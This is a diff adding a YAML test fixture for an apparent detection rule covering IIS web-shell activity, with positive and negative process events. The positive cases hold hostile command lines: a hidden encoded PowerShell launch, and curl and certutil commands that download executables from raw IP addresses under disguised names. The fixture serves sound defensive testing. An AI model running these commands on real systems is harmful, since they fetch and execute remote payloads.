@@ -1,0 +1,42 @@
+evidence:
+  - 'the IIS worker process (w3wp.exe) starts an encoded PowerShell command'
+  - 'download programs with curl or with an obfuscated certutil command'
+  - 'prints a random marker with echo first'
+positives:
+  - name: encoded PowerShell
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      ParentImage: 'C:\Windows\System32\inetsrv\w3wp.exe'
+      CommandLine: 'powershell -nop -w hidden -enc SQBFAFgA'
+  - name: curl
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\curl.exe'
+      ParentImage: 'C:\Windows\System32\inetsrv\w3wp.exe'
+      CommandLine: 'curl http://104.223.123.137:30004/file.exe -o C:\Windows\Temp\file.exe'
+  - name: certutil
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      ParentImage: 'C:\Windows\System32\inetsrv\w3wp.exe'
+      CommandLine: 'certutil -urlcache -f http://87.118.88.159:8000/ssr/Chrome-1.exe C:\Windows\Temp\Chrome-111.exe'
+  - name: echo marker, then a download
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Windows\System32\inetsrv\w3wp.exe'
+      CommandLine: 'cmd.exe /c echo HG1a2b3c4d & curl http://91.92.43.233:9091/svchost.exe -o C:\Users\Public\updater.exe'
+negatives:
+  - name: ASP.NET compiles a page
+    origin: synthetic
+    event:
+      Image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe'
+      ParentImage: 'C:\Windows\System32\inetsrv\w3wp.exe'
+      CommandLine: 'csc.exe /noconfig /fullpaths @App_Web_default.cmdline'
+  - name: an administrator opens PowerShell
+    origin: synthetic
+    event:
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      ParentImage: 'C:\Windows\explorer.exe'
+      CommandLine: 'powershell.exe'
